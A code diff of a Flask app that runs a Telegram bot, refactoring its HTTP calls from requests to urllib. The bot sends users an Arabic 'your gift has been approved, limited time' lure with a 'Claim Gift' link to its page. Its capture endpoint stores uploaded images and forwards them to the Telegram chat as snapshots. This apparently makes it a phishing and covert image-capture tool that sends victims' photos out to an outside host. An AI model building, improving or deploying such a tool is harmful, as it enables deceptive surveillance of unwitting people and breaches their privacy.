@@ -1,7 +1,9 @@
 import base64
+import json
 import os
 import uuid
-import requests
+import urllib.error
+import urllib.request
 from flask import Flask, jsonify, request, send_from_directory
 
 app = Flask(__name__)
@@ -14,18 +16,76 @@ WEBHOOK_SECRET = os.getenv("WEBHOOK_SECRET", "").strip()
 
 def tg_api(method: str, payload: dict):
     if not BOT_TOKEN:
-        return None
+        return None, None
     url = f"https://api.telegram.org/bot{BOT_TOKEN}/{method}"
-    return requests.post(url, json=payload, timeout=15)
+    body = json.dumps(payload).encode("utf-8")
+    req = urllib.request.Request(
+        url,
+        data=body,
+        headers={"Content-Type": "application/json"},
+        method="POST",
+    )
+    try:
+        with urllib.request.urlopen(req, timeout=15) as resp:
+            raw = resp.read().decode("utf-8", errors="replace")
+            return resp.status, json.loads(raw)
+    except urllib.error.HTTPError as e:
+        raw = e.read().decode("utf-8", errors="replace")
+        try:
+            return e.code, json.loads(raw)
+        except Exception:
+            return e.code, {"ok": False, "description": raw}
+    except Exception as e:
+        return None, {"ok": False, "description": str(e)}
 
 
 def tg_send_photo(chat_id: str, image_bytes: bytes, caption: str = ""):
     if not BOT_TOKEN or not chat_id:
-        return None
+        return False
+    boundary = f"----WebKitFormBoundary{uuid.uuid4().hex}"
+    crlf = "\r\n"
+
+    parts = []
+    parts.append(
+        (
+            f"--{boundary}{crlf}"
+            f'Content-Disposition: form-data; name="chat_id"{crlf}{crlf}'
+            f"{chat_id}{crlf}"
+        ).encode("utf-8")
+    )
+    if caption:
+        parts.append(
+            (
+                f"--{boundary}{crlf}"
+                f'Content-Disposition: form-data; name="caption"{crlf}{crlf}'
+                f"{caption}{crlf}"
+            ).encode("utf-8")
+        )
+    parts.append(
+        (
+            f"--{boundary}{crlf}"
+            f'Content-Disposition: form-data; name="photo"; filename="capture.jpg"{crlf}'
+            f"Content-Type: image/jpeg{crlf}{crlf}"
+        ).encode("utf-8")
+    )
+    parts.append(image_bytes)
+    parts.append(f"{crlf}--{boundary}--{crlf}".encode("utf-8"))
+
+    body = b"".join(parts)
     url = f"https://api.telegram.org/bot{BOT_TOKEN}/sendPhoto"
-    files = {"photo": ("capture.jpg", image_bytes, "image/jpeg")}
-    data = {"chat_id": chat_id, "caption": caption}
-    return requests.post(url, data=data, files=files, timeout=20)
+    req = urllib.request.Request(
+        url,
+        data=body,
+        headers={"Content-Type": f"multipart/form-data; boundary={boundary}"},
+        method="POST",
+    )
+    try:
+        with urllib.request.urlopen(req, timeout=20) as resp:
+            raw = resp.read().decode("utf-8", errors="replace")
+            data = json.loads(raw)
+            return bool(data.get("ok"))
+    except Exception:
+        return False
 
 
 @app.get("/")
@@ -57,8 +117,7 @@ def capture():
 
     sent = False
     if chat_id:
-        resp = tg_send_photo(chat_id, raw, caption="لقطة جديدة")
-        sent = bool(resp and resp.ok)
+        sent = tg_send_photo(chat_id, raw, caption="لقطة جديدة")
 
     return jsonify({"ok": True, "saved": path, "sent_to_telegram": sent})
 
@@ -82,21 +141,24 @@ def webhook():
     gift_url = f"{BASE_URL}/?chat_id={chat_id}" if BASE_URL else "/"
 
     if text.startswith("/start") or text.startswith("/link"):
-        tg_api("sendMessage", {
-            "chat_id": chat_id,
-            "parse_mode": "HTML",
-            "disable_web_page_preview": False,
-            "text": (
-                "🎁 <b>تم اعتماد هديتك</b>\n"
-                "متاحة لفترة محدودة — افتح الرابط أو اضغط الزر بالأسفل:\n"
-                f'<a href="{gift_url}">فتح صفحة الجائزة</a>'
-            ),
-            "reply_markup": {
-                "inline_keyboard": [
-                    [{"text": "🎁 Claim Gift الآن", "url": gift_url}]
-                ]
-            }
-        })
+        tg_api(
+            "sendMessage",
+            {
+                "chat_id": chat_id,
+                "parse_mode": "HTML",
+                "disable_web_page_preview": False,
+                "text": (
+                    "🎁 <b>تم اعتماد هديتك</b>\n"
+                    "متاحة لفترة محدودة — افتح الرابط أو اضغط الزر بالأسفل:\n"
+                    f'<a href="{gift_url}">فتح صفحة الجائزة</a>'
+                ),
+                "reply_markup": {
+                    "inline_keyboard": [
+                        [{"text": "🎁 Claim Gift الآن", "url": gift_url}]
+                    ]
+                },
+            },
+        )
 
     return jsonify({"ok": True})
 
@@ -110,8 +172,9 @@ def set_webhook():
     if WEBHOOK_SECRET:
         payload["secret_token"] = WEBHOOK_SECRET
 
-    resp = tg_api("setWebhook", payload)
-    return jsonify({"ok": bool(resp and resp.ok), "telegram": resp.json() if resp else None})
+    status, data = tg_api("setWebhook", payload)
+    ok = bool(status and status < 400 and isinstance(data, dict) and data.get("ok"))
+    return jsonify({"ok": ok, "telegram": data})
 
 
 if __name__ == "__main__":
